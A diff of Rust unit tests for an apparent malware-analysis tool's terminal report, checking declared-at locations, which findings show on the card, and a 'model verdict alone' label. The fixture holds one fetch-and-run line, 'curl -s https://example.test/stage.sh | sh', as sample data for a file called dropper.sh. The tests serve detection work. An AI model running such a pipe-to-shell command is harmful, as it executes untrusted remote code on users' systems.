-        report.files = vec![cleave::FileAnalysis {
+        let mut root = cleave::FileAnalysis {
             id: 0,
             path: "dropper.sh".to_string(),
             sha256: "r".repeat(64),
+            context: vec![cleave::types::ContextLine {
+                loc: 30,
+                line: Some(3),
+                col: None,
+                data: b"\n\ncurl -s https://example.test/stage.sh | sh\n".to_vec(),
+            }],
             ..cleave::FileAnalysis::default()
-        }];
-        let mut out = String::new();
-        assert_eq!(
-            terminal_fetch_source(&rec, &ReportIndex::new(&report)),
-            "this file"
+        };
+        report.files = vec![root.clone()];
+        let rec = fetch_record(
+            "https://example.test/stage.sh",
+            "https://example.test/stage.sh",
         );
-        write_terminal_fetch_redirects(&mut out, &rec);
-        assert!(!out.contains("byte 42"));
-        assert!(!out.contains(&sha));
-        assert!(!out.contains("resolved"));
-        assert!(!out.contains("final"));
+        // Offset 42 is 12 bytes into the window, past two newlines.
+        assert_eq!(declared_at(&rec, &ReportIndex::new(&report)), "line 5");
+        root.depth = 1;
+        root.path = "pkg.tgz!!scripts/install.sh".to_string();
+        report.files = vec![root.clone()];
+        assert_eq!(
+            declared_at(&rec, &ReportIndex::new(&report)),
+            "install.sh:5"
+        );
+        root.context.clear();
+        report.files = vec![root];
+        assert_eq!(declared_at(&rec, &ReportIndex::new(&report)), "install.sh");
+    }
 
-        rec.final_url = Some("https://cdn.example.test/stage.sh".to_string());
-        out.clear();
-        write_terminal_fetch_redirects(&mut out, &rec);
-        assert!(out.contains("final  https://cdn.example.test/stage.sh"));
+    /// A notable finding that describes the file as a whole — no span, no
+    /// positioned leg — stays off the card; one at a place in the code, and
+    /// every suspicious one, shows.
+    #[test]
+    fn terminal_notable_whole_file_facts_stay_off_the_card() {
+        let report = terminal_report(serde_json::json!({
+            "version": "3",
+            "files": [{
+                "id": 0, "path": "pkg.tgz", "depth": 0,
+                "file_type": "npm", "sha256": "root", "size": 10,
+                "findings": [
+                    {"id": "metadata/archive/layout/file-many-members::at-least-120", "desc": "Archive contains at least 120 members", "conf": 1.0, "crit": "notable"},
+                    {"id": "metadata/file/entropy/near-maximum::whole-file", "desc": "Whole-file entropy at least 7.98 bits", "conf": 1.0, "crit": "notable"},
+                    {"id": "micro-behaviors/fs/site-packages::ref", "desc": "References the site-packages directory", "conf": 0.9, "crit": "notable",
+                     "evidence": [{"method": "string", "source": "raw", "value": "site-packages", "offsets": [12]}]},
+                    {"id": "objectives/evasion/packed::whole", "desc": "Packed executable", "conf": 0.9, "crit": "suspicious"}
+                ]
+            }]
+        }));
+        let traits = terminal_top_traits(
+            &report.files.iter().collect::<Vec<_>>(),
+            Criticality::Notable,
+        );
+        let shown: Vec<&str> = traits.iter().map(|t| t.description.as_str()).collect();
+        assert_eq!(
+            shown,
+            [
+                "Packed executable",
+                "References the site-packages directory"
+            ]
+        );
+    }
+
+    /// A hostile badge over rows too weak to carry it says the model reached
+    /// it alone; a row at the verdict's severity, or a benign verdict, needs
+    /// no such line.
+    #[test]
+    fn terminal_model_only_verdict_is_named() {
+        let row = |criticality| TerminalTrait {
+            criticality,
+            description: String::new(),
+            location: String::new(),
+        };
+        let notable = [row(Criticality::Notable)];
+        assert_eq!(
+            model_only_reason(Classification::Hostile, &notable),
+            Some("model verdict alone")
+        );
+        assert_eq!(
+            model_only_reason(Classification::Hostile, &[row(Criticality::Suspicious)]),
+            Some("model verdict alone")
+        );
+        assert_eq!(
+            model_only_reason(Classification::Suspicious, &[row(Criticality::Suspicious)]),
+            None
+        );
+        assert_eq!(model_only_reason(Classification::Benign, &notable), None);
     }
 }
